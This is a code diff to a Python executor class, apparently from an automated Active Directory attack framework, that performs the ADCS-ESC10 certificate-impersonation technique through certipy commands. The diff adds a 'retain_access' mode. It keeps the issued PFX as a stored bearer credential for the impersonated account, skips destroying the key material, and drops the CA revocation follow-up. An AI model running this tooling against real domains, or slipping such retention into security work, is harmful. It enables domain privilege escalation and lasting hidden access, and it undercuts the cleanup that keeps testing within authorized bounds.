@@ -13,11 +13,12 @@ from __future__ import annotations
 import re
 from pathlib import Path
 
-from .. import proof
+from .. import proof, states
+from ..credential_store import CredentialStore
 from ..recommend import values
 from ._rollback_common import key_material_obligation, key_material_paths
 from .adcs_esc1 import ADCSESC1Executor, _RE_REQ_ISSUED
-from .base import StepRecord, redact_argv
+from .base import CAP_PFX, Credential, StepRecord, redact_argv
 
 
 _UPN = re.compile(r"^\s*userPrincipalName\s*:\s*(\S+)\s*$", re.I | re.M)
@@ -30,12 +31,30 @@ _SCHANNEL_ID = re.compile(r"Authenticated to [^\n]+ as:\s*['\"]?u:([^'\"\s]+)", 
 
 class ADCSESC10Executor(ADCSESC1Executor):
     technique = "ADCS-ESC10"
+    retention_supported = True
     verified_recipe = True  # proved with an authorized lab fixture; the default test principal lacks self-UPN write
     recovers_credentials = False
     recipe_ref = ("Lab-fixture-verified ADCS-ESC10 self-account UPN path: read original UPN or absence; "
                   "set target UPN; request User certificate; restore original UPN state "
                   "with independent read-back; certipy auth -ldap-shell must bind "
-                  "as the target; destroy issued PFX")
+                  "as the target; destroy issued PFX by default or retain the proved bearer")
+
+    def _retained_pfx(self, ctx, principal, pfx):
+        if not pfx:
+            raise ValueError("missing bearer material")
+        material = Path(pfx)
+        if not material.is_file() or not material.stat().st_size:
+            raise ValueError("missing bearer material")
+        material.chmod(0o600)
+        account = self._upn(principal, ctx.config.domain)
+        credential = Credential(
+            state=states.cred_for(account), channel=CAP_PFX,
+            value=str(material), principal=account, domain=ctx.config.domain,
+            secret_type="pfx", source_technique=self.technique,
+            auth_usable=False,
+        )
+        CredentialStore.from_config(ctx.config).upsert([credential])
+        return [credential]
 
     def param_specs(self, ctx, finding):
         specs = super().param_specs(ctx, finding)
@@ -53,7 +72,9 @@ class ADCSESC10Executor(ADCSESC1Executor):
             f"certipy-ad req -ca {v['ca']} -template {v['template']} -target {v['ca_host']}",
             "certipy-ad account update -upn <original-or-empty> + independent account read-back",
             "certipy-ad auth -pfx *** -ldap-shell (Schannel must map to target)",
-            "ROLLBACK: destroy issued PFX and verify original UPN remains restored",
+            ("RETAIN: store the proved PFX; verify original UPN remains restored"
+             if ctx.config.retain_access else
+             "ROLLBACK: destroy issued PFX and verify original UPN remains restored"),
         ]
 
     @staticmethod
@@ -110,6 +131,7 @@ class ADCSESC10Executor(ADCSESC1Executor):
 
     def execute(self, ctx, finding, params):
         cfg, v = ctx.config, values(params)
+        artifact = {}
         sam = self._sam(cfg.username)
         target_upn = self._upn(v["impersonate"], cfg.domain)
         out_dir = Path(ctx.output_dir)
@@ -120,7 +142,12 @@ class ADCSESC10Executor(ADCSESC1Executor):
                     "rollback": {"performed": False, "method": None, "verified": False}}
 
         def finish(terminal=None, complete=False):
-            return self._artifact(steps, gate, mutation, terminal, complete, errors)
+            artifact.update(self._artifact(steps, gate, mutation, terminal, complete, errors))
+            return artifact
+
+        if cfg.retain_access and ctx.composed:
+            errors.append("retention_unsupported_in_composed_chain")
+            return finish()
 
         read_ok, original = self._account_read(ctx, sam, steps)
         if not read_ok or (original is not None and original.casefold() == target_upn.casefold()):
@@ -206,14 +233,26 @@ class ADCSESC10Executor(ADCSESC1Executor):
         if not auth_ok:
             errors.append("schannel_mapping_not_proved")
 
+        retained = False
+        if cfg.retain_access and auth_ok:
+            try:
+                artifact["_retained_credentials"] = self._retained_pfx(
+                    ctx, v["impersonate"], pfx)
+            except (OSError, ValueError, TypeError):
+                errors.append("retention_persistence_failed")
+            else:
+                mutation["retained"] = True
+                retained = True
         paths = key_material_paths(ctx._pending_teardown)
-        key_ok = self._destroy_key_material(paths, steps)
+        key_ok = True if retained else self._destroy_key_material(paths, steps)
         mutation["rollback"].update(
             performed=True, verified=bool(restored and key_ok),
-            method="restore original UPN with read-back + destroy issued PFX")
+            method=("restore original UPN with read-back; retain proved PFX"
+                    if retained else
+                    "restore original UPN with read-back + destroy issued PFX"))
         if not mutation["rollback"]["verified"]:
             errors.append("rollback_unverified")
-        if serial:
+        if serial and not retained:
             errors.append(f"advisory:ca_db_revocation_followup:serial={serial}")
         terminal = proof.build_terminal_fact(
             self.terminal_kind, ok=auth_ok, impersonated=v["impersonate"],
@@ -224,7 +263,8 @@ class ADCSESC10Executor(ADCSESC1Executor):
                                           v["template"], target_sam, "schannel"),
             extra={"ca": v["ca"], "template": v["template"], "ca_host": v["ca_host"]},
         )
-        return finish(terminal, bool(auth_ok and mutation["rollback"]["verified"]))
+        return finish(terminal, bool(auth_ok and mutation["rollback"]["verified"]
+                                     and (retained or not cfg.retain_access)))
 
     def teardown(self, ctx, obligation):
         restored = self._restore_upn(ctx, obligation)
